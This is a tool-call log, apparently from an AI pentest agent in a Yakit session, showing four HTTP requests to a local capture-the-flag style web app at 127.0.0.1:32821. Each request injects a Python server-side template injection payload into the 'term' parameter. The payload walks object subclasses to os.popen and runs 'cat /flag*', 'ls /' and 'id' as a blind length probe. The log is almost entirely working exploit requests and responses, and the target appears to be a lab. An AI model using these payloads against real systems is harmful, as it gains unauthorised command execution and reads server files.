+Total: 4, Sent: 4, Responses: 4, Filtered: 0, Transport errors: 0
+Status distribution: map[200:4]
+
+--- Request #1 ---
+URL: http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__()
+Path: /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__()
+HTTPS: false
+Status: 200
+Size: 7292 bytes
+Duration: 68ms
+request #1 packet (preview):
+GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__() HTTP/1.1
+Host: 127.0.0.1:32821
+Cookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y
+
+
+Full response: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-3287806306.txt
+Response (truncated):
+HTTP/1.1 200 OK
+Date: Mon, 30 Nov 2026 13:19:07 GMT
+Server
+
+--- Request #2 ---
+URL: http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__()
+Path: /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__()
+HTTPS: false
+Status: 200
+Size: 14684 bytes
+Duration: 51ms
+request #2 packet (preview):
+GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__() HTTP/1.1
+Host: 127.0.0.1:32821
+Cookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y
+
+
+Full response: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-2801552597.txt
+Response (truncated):
+HTTP/1.1 200 OK
+Date: Mon, 30 Nov 2026 13:19:07 GMT
+Server
+
+--- Request #3 ---
+URL: http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100
+Path: /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100
+HTTPS: false
+Status: 200
+Size: 16225 bytes
+Duration: 105ms
+request #3 packet (preview):
+GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100 HTTP/1.1
+Host: 127.0.0.1:32821
+Cookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y
+
+
+Full response: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-3674190129.txt
+Response (truncated):
+HTTP/1.1 200 OK
+Date: Mon, 30 Nov 2026 13:19:07 GMT
+Server
+
+--- Request #4 ---
+URL: http://127.0.0.1:32821/amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__()
+Path: /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__()
+HTTPS: false
+Status: 200
+Size: 9140 bytes
+Duration: 97ms
+request #4 packet (preview):
+GET /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__() HTTP/1.1
+Host: 127.0.0.1:32821
+Cookie: session=eyJ1c2VyX2lkIjoxfQ.aw12Ug.8tYgXxsTtulZy4iEtaYS0tUIM8Y
+
+
+Full response: /home/djx/Agent/Graduation project/.yakit-profile/temp/http-response-2619055808.txt
+Response (truncated):
+HTTP/1.1 200 OK
+Date: Mon, 30 Nov 2026 13:19:07 GMT
+Server
+
+=== Results Summary Table ===
+Index | Path | Status | Size | Duration | Filter
+1 | /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27cat%20/flag*%27).read().__len__() | 200 | 7292 | 68ms | 
+2 | /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().__len__() | 200 | 14684 | 51ms | 
+3 | /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27ls%20/%27).read().count(%27flag%27)*100 | 200 | 16225 | 105ms | 
+4 | /amortization?term=().__class__.__base__.__subclasses__()[326].__init__.__globals__[%27os%27].popen(%27id%27).read().__len__() | 200 | 9140 | 97ms | 
+
+[info] multi-packet summary: requests=4, sent=4, responses=4, filtered=0, errors=0, status=map[200:4]
+
+
+ARTIFACT:
+- combined: /home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/combined_output.txt
+- result: /home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/result.json
+``````````
+
+## Artifact Files
+
+- [Combined output](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/combined_output.txt)
+- [Stdout](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/stdout.txt)
+- [Stderr](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/stderr.txt)
+- [Result](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/result.json)
+- [Manifest](/home/djx/Agent/Graduation project/.yakit-profile/aispace/24_session_20261130_326d7/task_react-http12700132821certain_ssti_vu-3MpP54Ys/tool_calls/23_do_http_request_os_popen_length_probe/manifest.json)
